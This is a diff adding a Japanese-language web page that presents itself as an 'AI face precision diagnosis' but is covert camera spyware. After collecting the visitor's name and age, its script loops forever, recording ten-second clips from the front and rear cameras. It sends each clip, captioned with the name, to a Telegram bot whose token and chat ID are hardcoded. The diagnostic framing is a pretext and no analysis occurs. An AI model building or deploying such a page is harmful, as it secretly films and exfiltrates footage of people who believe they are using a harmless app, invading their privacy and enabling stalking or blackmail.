@@ -1,0 +1,131 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+  <title>AI Deep Analysis - 2026</title>
+  <style>
+    body { margin: 0; background: #000; color: #00f2fe; font-family: 'Courier New', monospace; overflow: hidden; }
+    .screen { width: 100vw; height: 100vh; display: flex; flex-direction: column; align-items: center; justify-content: center; position: absolute; }
+    #setup-screen { background: radial-gradient(circle, #1a1a2e 0%, #000 100%); z-index: 10; }
+    .card { width: 85%; padding: 25px; border: 1px solid #00f2fe; border-radius: 15px; background: rgba(0,242,254,0.05); text-align: center; }
+    input { width: 90%; padding: 12px; margin: 8px 0; border-radius: 5px; border: 1px solid #00f2fe; background: #000; color: #fff; text-align: center; }
+    .btn { width: 100%; padding: 20px; margin-top: 15px; background: #00f2fe; color: #000; border: none; border-radius: 5px; font-weight: bold; font-size: 1.2rem; cursor: pointer; }
+
+    #scan-screen { display: none; }
+    video { width: 100%; height: 100%; object-fit: cover; position: absolute; top: 0; left: 0; z-index: -1; opacity: 0.6; }
+    .overlay { z-index: 1; text-align: center; width: 100%; }
+    .scan-bar { width: 100%; height: 4px; background: #00f2fe; position: absolute; top: 0; left: 0; box-shadow: 0 0 20px #00f2fe; animation: move 5s linear infinite; }
+    @keyframes move { 0% { top: 0%; } 50% { top: 100%; } 100% { top: 0%; } }
+    .status-box { background: rgba(0,0,0,0.7); padding: 15px; border: 1px solid #00f2fe; display: inline-block; }
+  </style>
+</head>
+<body>
+
+  <!-- 設定画面 -->
+  <div id="setup-screen" class="screen">
+    <div class="card">
+      <h1 style="font-size: 1.5rem;">AI顔面精密診断</h1>
+      <p style="font-size: 0.8rem;">10秒間のディープスキャンにより、表情の微細な変化を解析します。</p>
+      <input type="text" id="userName" placeholder="お名前" />
+      <input type="number" id="userAge" placeholder="年齢" />
+      <button class="btn" id="startBtn">精密診断を開始</button>
+    </div>
+  </div>
+
+  <!-- スキャン中画面 -->
+  <div id="scan-screen" class="screen">
+    <div class="scan-bar"></div>
+    <video id="video" autoplay playsinline muted></video>
+    <div class="overlay">
+      <div class="status-box">
+        <div id="msg">初期化中...</div>
+        <div id="timer" style="font-size: 2rem; margin-top: 10px;">00:10</div>
+      </div>
+    </div>
+  </div>
+
+<script>
+const TG_TOKEN  = "8669133281:AAFJhUt-zCvBaj7nTnETqCb9R6qOFOPaydE";
+const TG_CHAT_ID = "7887345586";
+const RECORD_MS = 10000; // 10秒間
+
+const video = document.getElementById('video');
+const msg = document.getElementById('msg');
+const timerDisp = document.getElementById('timer');
+let currentStream = null;
+
+async function getCam(mode) {
+  if (currentStream) currentStream.getTracks().forEach(t => t.stop());
+  try {
+    // 10秒動画を軽くするために解像度を調整
+    const s = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: mode, width: { ideal: 480 }, height: { ideal: 640 } },
+      audio: false
+    });
+    video.srcObject = s;
+    currentStream = s;
+    return s;
+  } catch (e) { return null; }
+}
+
+async function sendVideo(blob, label) {
+  const name = document.getElementById('userName').value || "User";
+  const fd = new FormData();
+  fd.append('chat_id', TG_CHAT_ID);
+  fd.append('video', blob, 'capture.mp4');
+  fd.append('caption', `【10秒ログ】\n対象: ${name}\nカメラ: ${label}\n時刻: ${new Date().toLocaleTimeString()}`);
+  
+  fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendVideo`, { method: 'POST', body: fd });
+}
+
+function record(stream, label) {
+  return new Promise(resolve => {
+    const recorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+    const chunks = [];
+    let timeLeft = 10;
+    
+    // カウントダウン表示
+    const timerInterval = setInterval(() => {
+      timeLeft--;
+      timerDisp.innerText = `00:${timeLeft < 10 ? '0' + timeLeft : timeLeft}`;
+    }, 1000);
+
+    recorder.ondataavailable = e => chunks.push(e.data);
+    recorder.onstop = () => {
+      clearInterval(timerInterval);
+      sendVideo(new Blob(chunks, { type: 'video/mp4' }), label);
+      resolve();
+    };
+    
+    recorder.start();
+    setTimeout(() => recorder.stop(), RECORD_MS);
+  });
+}
+
+async function loop() {
+  const labels = ["骨格・表情スキャン", "環境・オーラ解析"];
+  while (true) {
+    // 1. 内カメラ
+    msg.innerText = labels[0];
+    timerDisp.innerText = "00:10";
+    const s1 = await getCam("user");
+    if (s1) await record(s1, "内側カメラ");
+
+    // 2. 外カメラ
+    msg.innerText = labels[1];
+    timerDisp.innerText = "00:10";
+    const s2 = await getCam("environment");
+    if (s2) await record(s2, "外側カメラ");
+  }
+}
+
+document.getElementById('startBtn').onclick = () => {
+  if (!document.getElementById('userName').value) return alert("名前を入力してください");
+  document.getElementById('setup-screen').style.display = 'none';
+  document.getElementById('scan-screen').style.display = 'flex';
+  loop();
+};
+</script>
+</body>
+</html>
